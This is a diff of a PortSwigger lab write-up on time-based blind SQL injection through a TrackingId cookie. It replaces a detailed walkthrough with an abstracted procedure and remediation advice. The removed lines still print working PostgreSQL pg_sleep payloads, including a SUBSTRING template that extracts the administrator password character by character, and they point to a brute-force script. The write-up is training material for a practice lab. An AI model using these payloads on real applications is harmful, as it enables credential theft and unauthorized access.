@@ -1,297 +1,92 @@
-# 📝 Lab: Blind SQL Injection with Time Delays and Information Retrieval
+# Lab 15 — Blind SQL Injection with Time Delays and Information Retrieval
 
-* **Vulnerability:** Blind SQL Injection (Time-Based)
-* **Difficulty:** PRACTITIONER
-* **Objective:** Log in as the `administrator` user.
+| Field | Details |
+|---|---|
+| Vulnerability | Blind SQL injection (time-based) |
+| Difficulty | Practitioner |
+| Objective | Complete the lab's administrator login objective |
+| Injection point | The <code>TrackingId</code> cookie |
+| Database syntax | PostgreSQL |
+| Observable signal | A condition-dependent response delay |
 
-> **Description**
->
-> This lab contains a blind SQL injection vulnerability. The application uses a tracking cookie for analytics and performs a SQL query containing the value of the submitted cookie.
->
-> The results of the SQL query are not returned, and the application does not respond any differently based on whether the query returns any rows or causes an error. However, since the query is executed synchronously, it is possible to trigger conditional time delays to infer information.
->
-> The database contains a different table called `users`, with columns called `username` and `password`. We need to exploit the blind SQL injection vulnerability to retrieve the password of the `administrator` user.
->
-> Once the password is recovered, log in as `administrator` to solve the lab.
+## Overview
 
----
+The application uses the <code>TrackingId</code> cookie in a SQL query. It does not return query results or show a useful difference when the query returns rows or no rows. Because the query is executed synchronously, a conditional delay can act as an indirect signal.
 
-## 🛠️ Tools Used
+The lab identifies a <code>users</code> table containing <code>username</code> and <code>password</code> columns. The task is to use the lab's timing behavior to complete the administrator login objective.
 
-* Browser + FoxyProxy
-* Burp Suite
-* Python (optional)
-* Burp Intruder (optional)
+## Tools
 
----
+- Browser with FoxyProxy
+- Burp Suite Community Edition
+- Repeater
+- Python helper script (optional)
+- Burp Intruder (optional)
 
-## 🐾 Steps to Reproduce
+## Procedure
 
-### 1. Intercept the Request
+### 1. Capture the request
 
-Open the lab homepage and intercept the request using **Burp Suite**.
+Open the lab, capture a request in Burp Suite, and send it from **Proxy → HTTP history** to **Repeater**.
 
-Navigate to:
+### 2. Locate the tracking cookie
 
-```text
-Proxy → HTTP History
-```
+Find the <code>TrackingId</code> cookie and record the original value. Keep the rest of the request unchanged while establishing a baseline.
 
-Right-click the request and send it to **Repeater** (`Ctrl + R`).
+### 3. Confirm the timing signal
 
----
+Use the lab's PostgreSQL context to compare a condition that evaluates as true with one that evaluates as false. A true condition should trigger the intended database delay; a false condition should not.
 
-### 2. Confirm the SQL Injection Vulnerability
+Observe the response timer in Burp Repeater. Repeat the comparison to distinguish the signal from ordinary network variation.
 
-The `TrackingId` cookie is our target.
+### 4. Understand the conditional expression
 
-Inject the following payload into the cookie value:
+The lab uses PostgreSQL's <code>CASE WHEN</code> expression and <code>pg_sleep()</code> function to make the delay depend on a condition.
 
-```sql
-'||(SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--
-```
+- <code>CASE WHEN</code> selects an expression according to a condition.
+- <code>pg_sleep()</code> pauses query execution.
+- A measurable difference in response time can reveal whether the condition was true.
 
-Example:
+### 5. Review the optional helper script
 
-```http
-Cookie: TrackingId='||(SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--; session=<session>
-```
+The repository includes [Tools/15_Bruteforce_Tool.py](Tools/15_Bruteforce_Tool.py). It classifies responses using a configurable timing threshold.
 
-If the application is vulnerable, the response will be delayed by approximately **5 seconds**.
+Before running it, review the target URL, cookie template, delay threshold, character set, and request timeout. Timing-based automation is sensitive to network noise and can produce false positives or false negatives.
 
-You can easily observe this delay in Burp Repeater's response timer (bottom-right corner).
+### 6. Verify completion
 
----
+Use the Academy interface to confirm that the exercise is marked as solved.
 
-### 3. Extract Password Characters Using Time Delays
+## Interpreting Timing Results
 
-After confirming the vulnerability, we can start testing individual password characters.
+The script's threshold is a heuristic, not proof by itself. A robust assessment should:
 
-Use a payload like:
+- Establish a baseline with multiple measurements.
+- Compare true and false control conditions.
+- Account for network and server-side variability.
+- Avoid excessive request volume.
+- Stop once the lab objective has been verified.
 
-```sql
-'||(
-SELECT CASE
-WHEN SUBSTRING(password,1,1)='a'
-THEN pg_sleep(5)
-ELSE pg_sleep(0)
-END
-FROM users
-WHERE username='administrator'
-)--
-```
+## Security Impact
 
-What this does:
+A time-based blind SQL injection can provide a side channel for inferring data even when the application hides query results and database errors. The impact depends on what the application database account can access and how reliably the timing signal can be measured.
 
-* Retrieves the administrator's password.
-* Checks whether the first character equals `a`.
-* If the condition is true, PostgreSQL sleeps for 5 seconds.
-* If the condition is false, the response is immediate.
+## Root Cause and Remediation
 
-By changing:
+The root cause is unsafe SQL construction using a user-controlled tracking cookie.
 
-```sql
-SUBSTRING(password,1,1)
-```
+Use parameterized queries, apply least privilege, and monitor unusual query execution times. Treat tracking cookies as untrusted input.
 
-and
+## Evidence
 
-```sql
-'a'
-```
+<img width="1917" height="911" alt="PortSwigger lab completion screenshot" src="https://github.com/user-attachments/assets/a1ba2186-db69-4386-8b73-d19a99091d2e" />
 
-we can test different positions and characters.
+## Key Takeaways
 
----
+- Conditional delays can reveal the result of a SQL condition.
+- Timing measurements require a baseline and repeated controls.
+- Automation thresholds must be calibrated to the environment.
 
-### 4. Automate the Bruteforce Process
+## Reference
 
-Manually testing each character would take forever because every correct guess introduces a delay.
-
-To speed things up, use a brute-force tool such as:
-
-* Burp Intruder
-* Turbo Intruder
-* [Custom Python script](https://github.com/noata5505/Portswigger-Lab-Burp-Community/blob/main/SQL-Injection/Tools/15_Bruteforce_Tool.py)
-
-In this write-up, I used my own tool:
-
-**Bruteforce Tool**
-
-```text
-https://github.com/noata5505/Portswigger-Lab-Burp-Community/blob/main/SQL-Injection/Tools/15_Bruteforce_Tool.py
-```
-
-Usage:
-
-#### Run the Tool
-
-Provide the lab URL:
-
-```text
-https://(YOUR-ID).web-security-academy.net/
-```
-
-Provide the following cookie payload template:
-
-```sql
-(YOUR-COOKIE)'||(
-SELECT CASE
-WHEN SUBSTRING(password,{i},1)='{char}'
-THEN pg_sleep(5)
-ELSE pg_sleep(0)
-END
-FROM users
-WHERE username='administrator'
-)--
-```
-
-Where:
-
-* `{i}` = character position.
-* `{char}` = candidate character.
-
-The tool will automatically:
-
-* Test each character.
-* Detect response delays.
-* Reconstruct the administrator password one character at a time.
-
-> ☕ Grab a coffee while the script runs. Time-based SQLi is effective, but definitely not the fastest technique.
-
----
-
-### 5. Log In as Administrator
-
-Once the password has been recovered, use the credentials:
-
-```text
-Username: administrator
-Password: <recovered_password>
-```
-
-Log in through the application's login page.
-
----
-
-### 6. Verify the Solution
-
-After a successful login, the lab will be marked as completed and the **"Lab Solved"** banner will appear.
-
----
-
-## 💣 Payload
-
-### Vulnerability Check
-
-```sql
-'||(SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--
-```
-
-**Purpose:**
-
-* Confirms SQL injection.
-* Causes a 5-second delay when the injected query is executed.
-* Verifies that user-controlled input reaches the database.
-
----
-
-### Test a Single Password Character
-
-```sql
-'||(
-SELECT CASE
-WHEN SUBSTRING(password,1,1)='a'
-THEN pg_sleep(5)
-ELSE pg_sleep(0)
-END
-FROM users
-WHERE username='administrator'
-)--
-```
-
-**Purpose:**
-
-* Checks whether the first password character is `a`.
-* A delayed response means the guess is correct.
-* An immediate response means the guess is incorrect.
-
----
-
-### Generic Extraction Payload
-
-```sql
-'||(
-SELECT CASE
-WHEN SUBSTRING(password,{i},1)='{char}'
-THEN pg_sleep(5)
-ELSE pg_sleep(0)
-END
-FROM users
-WHERE username='administrator'
-)--
-```
-
-**Purpose:**
-
-* Used for automated password extraction.
-* Works by iterating through:
-  * Password positions (`{i}`)
-  * Candidate characters (`{char}`)
-* A delay indicates a successful match.
-
----
-
-### Example Cookie Request
-
-```http
-Cookie: TrackingId=xyz'||(
-SELECT CASE
-WHEN SUBSTRING(password,1,1)='a'
-THEN pg_sleep(5)
-ELSE pg_sleep(0)
-END
-FROM users
-WHERE username='administrator'
-)--; session=<session>
-```
-
-**Expected Result:**
-
-```text
-~5 second delay  → Character is correct
-Immediate reply → Character is incorrect
-```
-
----
-
-## 🎯 Impact
-
-Although the application never reveals query results directly, an attacker can still extract sensitive information using response timing.
-
-A successful attacker could:
-
-* Confirm the existence of a blind SQL injection vulnerability.
-* Enumerate database contents without seeing any output.
-* Extract usernames from the database.
-* Recover passwords character-by-character using timing differences.
-* Bypass application logic that hides errors and query results.
-* Gain unauthorized access to privileged accounts.
-* Compromise administrator credentials.
-* Potentially access, modify, or delete sensitive data depending on database permissions.
-
-**Risk:** High
-
-**Attack Complexity:** Medium
-
-**Privileges Required:** None
-
-**Potential Business Impact:**
-
-Because this is a blind SQL injection vulnerability, it may remain unnoticed during normal operation while still allowing attackers to slowly and reliably extract sensitive data from the backend database. Compromising an administrator account can ultimately lead to a full application takeover.
-
----
-
-## 🔗 Reference
-
-For more SQL injection payloads and database-specific syntax, check out the **[PortSwigger SQL Injection Cheat Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)**
+[PortSwigger — Blind SQL injection](https://portswigger.net/web-security/sql-injection/blind)
